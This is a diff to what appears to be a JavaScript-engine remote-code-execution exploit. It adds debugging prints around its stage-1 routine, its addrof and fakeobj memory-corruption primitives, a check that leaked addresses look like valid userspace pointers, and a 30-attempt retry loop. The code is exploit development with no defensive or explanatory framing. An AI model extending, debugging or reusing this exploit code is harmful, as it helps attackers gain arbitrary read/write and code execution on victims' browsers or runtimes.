@@ -8632,7 +8632,14 @@ async function _aarw_main() {
             }
             print("[diag] _make_rw: arrs allocated");
 
-            mk_stage1();
+            print("[diag] _make_rw: calling mk_stage1()...");
+            try {
+                mk_stage1();
+                print("[diag] _make_rw: mk_stage1() completed successfully");
+            } catch (e) {
+                print("[diag] _make_rw: mk_stage1() threw: " + (e?.message || String(e)));
+                throw e;
+            }
             print("[diag] _make_rw: mk_stage1 completed");
             // GC is fine now
             if (verify) _dgc(10000);
@@ -8785,6 +8792,22 @@ async function _aarw_main() {
                                 };
                                 p_rce.addrof52 = (o) => util._f2i(p_rce.addrof(o));
                                 p_rce.fakeobj52 = (a) => p_rce.fakeobj(util._i2f(a));
+                                
+                                // DIAGNOSTIC: test addrof immediately
+                                print("[diag] pwn: testing addrof on simple object...");
+                                const testObj = {x: 1};
+                                const testAddr = p_rce.addrof(testObj);
+                                print("[diag] pwn: addrof result = 0x" + testAddr.toString(16));
+                                
+                                // Check if address looks valid (userspace range)
+                                const addrNum = Number(testAddr);
+                                if (isNaN(addrNum) || addrNum < 0x100000000 || addrNum > 0x7fffffffffff) {
+                                    print("[diag] pwn: WARNING - addrof returned suspicious address: 0x" + testAddr.toString(16));
+                                    print("[diag] pwn: this will likely cause segfault on read64");
+                                } else {
+                                    print("[diag] pwn: addrof looks valid, proceeding");
+                                }
+                                
                                 return;
                             }
                         }
@@ -8800,18 +8823,24 @@ async function _aarw_main() {
         }
 
         function _make_stage1(util, p_rce) {
+            print("[diag] _make_stage1: ENTER, starting exp()");
             let run = exp();
+            print("[diag] _make_stage1: exp() created, starting 30 attempts");
             
             const N = 30; // tunable count
             for (let i = 0; i < N; ++i) {
                 try {
+                    print(`[diag] _make_stage1: attempt ${i+1}/${N}...`);
                     run(util, p_rce);
+                    print(`[diag] _make_stage1: SUCCESS with ${i+1} unit tries`);
                     print(`success with ${i+1} unit tries`);
                     return;
                 } catch (e) {
+                    print(`[diag] _make_stage1: attempt ${i+1} failed: ${e?.message || String(e)}`);
                     // log('retrying! ' + e);
                 }
             }
+            print("[diag] _make_stage1: all 30 attempts failed, throwing TryAgainError");
             throw new TryAgainError();
         }
 
